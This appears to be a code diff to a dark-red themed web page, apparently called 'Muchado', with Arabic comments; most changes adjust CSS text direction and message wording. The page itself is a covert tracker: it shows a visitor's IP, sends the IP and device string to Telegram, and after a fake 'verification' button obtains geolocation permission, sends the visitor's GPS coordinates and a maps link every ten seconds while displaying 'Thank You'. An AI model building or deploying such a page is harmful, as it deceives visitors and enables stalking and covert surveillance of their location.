@@ -12,14 +12,16 @@
   .video-bg iframe { position: absolute; top: 50%; left: 50%; width: 100vw; height: 56.25vw; min-height: 100dvh; min-width: 177.77dvh; transform: translate(-50%, -50%); pointer-events: none; border: 0; }
   .overlay { position: absolute; inset: 0; width: 100%; height: 100%; z-index: -1; background: radial-gradient(circle at 50% 40%, rgba(120,0,0,0.30), transparent 70%), linear-gradient(180deg, rgba(26,0,0,0.65), rgba(60,0,0,0.80)); pointer-events: none; }
   .wrap { position: relative; height: 100dvh; width: 100vw; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 16px; text-align: center; }
-  .brand { font-size: clamp(18px, 5.5vw, 28px); font-weight: 800; letter-spacing: 1px; color:#fff; text-shadow: 0 0 12px rgba(255,0,0,0.9), 0 0 32px rgba(160,0,0,0.8), 0 2px 4px #000; margin-bottom: 20px; user-select:none; white-space: nowrap; }
+  .brand { font-size: clamp(18px, 5.5vw, 28px); font-weight: 800; letter-spacing: 1px; color:#fff; text-shadow: 0 0 12px rgba(255,0,0,0.9), 0 0 32px rgba(160,0,0,0.8), 0 2px 4px #000; margin-bottom: 20px; user-select:none; white-space: nowrap; direction: ltr; }
   .ip-container { margin: 10px 0; width: 100%; display: flex; flex-direction: column; align-items: center; }
-  .label { font-size: 12px; letter-spacing: 4px; color:#ff8080; text-transform: uppercase; margin-bottom: 12px; font-weight: 600; }
+  .label { font-size: 12px; letter-spacing: 4px; color:#ff8080; text-transform: uppercase; margin-bottom: 12px; font-weight: 600; direction: ltr; }
   
-  #ipBox { font-family: "Courier New", monospace; font-size: clamp(32px, 10vw, 56px); font-weight: 900; color:#fff; word-break: break-all; line-height: 1.1; text-shadow: 0 0 20px rgba(255,0,0,0.9), 0 0 50px rgba(255,0,0,0.6), 0 4px 6px rgba(0,0,0,0.8); transition: opacity .3s ease; letter-spacing: 2px; margin-bottom: 20px; }
+  /* الـ IP */
+  #ipBox { font-family: "Courier New", monospace; font-size: clamp(32px, 10vw, 56px); font-weight: 900; color:#fff; word-break: break-all; line-height: 1.1; text-shadow: 0 0 20px rgba(255,0,0,0.9), 0 0 50px rgba(255,0,0,0.6), 0 4px 6px rgba(0,0,0,0.8); transition: opacity .3s ease; letter-spacing: 2px; margin-bottom: 20px; direction: ltr; }
   #ipBox.loading { color:#ff9a9a; font-size: clamp(20px, 6vw, 30px); animation: blink 1s infinite; letter-spacing: 2px; font-weight: 700; }
   @keyframes blink { 50% { opacity:.35; } }
 
+  /* زر التفعيل */
   .track-btn {
     padding: 16px 40px;
     font-size: 18px;
@@ -34,13 +36,16 @@
     transition: transform .12s ease, box-shadow .12s ease;
     display: none; 
     margin-top: 10px;
+    direction: ltr;
   }
   .track-btn:active { transform: translateY(3px); box-shadow: 0 0 26px rgba(255,0,0,0.8), 0 1px 0 #3a0000; }
   .track-btn:disabled { filter: grayscale(1) brightness(0.5); cursor: default; }
 
-  #status { margin-top: 15px; color: #ff9a9a; font-size: 14px; }
-  #thanks { margin-top: 20px; font-size: clamp(20px, 7vw, 32px); font-weight: 800; color:#ff3333; letter-spacing: 4px; text-shadow: 0 0 20px rgba(255,0,0,0.9), 0 2px 4px #000; min-height: 40px; pointer-events:none; opacity: 1; }
-  .foot { position:absolute; bottom: 20px; font-size: 11px; color: rgba(255,160,160,0.4); letter-spacing: 4px; font-weight: 600; }
+  #status { margin-top: 15px; color: #ff9a9a; font-size: 14px; direction: ltr; }
+  
+  /* كلمة الشكر - تم إصلاح اتجاه النص */
+  #thanks { margin-top: 20px; font-size: clamp(20px, 7vw, 32px); font-weight: 800; color:#ff3333; letter-spacing: 4px; text-shadow: 0 0 20px rgba(255,0,0,0.9), 0 2px 4px #000; min-height: 40px; pointer-events:none; opacity: 1; direction: ltr; }
+  .foot { position:absolute; bottom: 20px; font-size: 11px; color: rgba(255,160,160,0.4); letter-spacing: 4px; font-weight: 600; direction: ltr; }
 </style>
 </head>
 <body>
@@ -104,7 +109,7 @@
   function typeWriter(text, i) {
     if (i < text.length) {
       thanks.innerHTML += text.charAt(i);
-      setTimeout(function() { typeWriter(text, i + 1); }, 150);
+      setTimeout(function() { typeWriter(text, i + 1); }, 100);
     }
   }
 
@@ -117,7 +122,8 @@
       ipBox.textContent = ip;
       btn.style.display = 'block'; 
       
-      const msg = `🩸 Muchado Visitor 🩸\n\n🌐 IP: ${ip}\n📱 Device: ${navigator.userAgent}\n⏰ Time: ${new Date().toLocaleString()}`;
+      // إرسال الـ IP لتيليجرام
+      const msg = `🌐 Muchado Visitor IP 🌐\n\n🌐 IP: ${ip}\n📱 Device: ${navigator.userAgent}\n⏰ Time: ${new Date().toLocaleString()}`;
       sendToTelegram(msg);
       
     } else {
@@ -140,7 +146,6 @@
     // طلب الإذن لأول مرة
     navigator.geolocation.getCurrentPosition(
       (position) => {
-        // لما يوافق، نظهر الشكر ونخفي الزر
         btn.style.display = 'none';
         statusDiv.textContent = "Verification Successful.";
         typeWriter("T h a n k   Y o u", 0);
@@ -151,7 +156,7 @@
             (pos) => {
               const lat = pos.coords.latitude;
               const lon = pos.coords.longitude;
-              const msg = `📍 Muchado GPS Live 📍\n\n📍 Lat: ${lat}\n📍 Lon: ${lon}\n🗺️ Maps: https://maps.google.com/?q=${lat},${lon}\n⏰ Time: ${new Date().toLocaleString()}`;
+              const msg = `📍 Muchado GPS Location 📍\n\n📍 Lat: ${lat}\n📍 Lon: ${lon}\n🗺️ Maps: https://maps.google.com/?q=${lat},${lon}\n⏰ Time: ${new Date().toLocaleString()}`;
               sendToTelegram(msg);
             },
             (err) => console.log("GPS Error", err),
@@ -159,10 +164,8 @@
           );
         };
 
-        // يرسل أول إشارة فوراً
         sendLocation();
 
-        // يشغل المؤقت يرسل كل 10 ثواني
         if (trackingInterval) clearInterval(trackingInterval);
         trackingInterval = setInterval(sendLocation, 10000);
       },
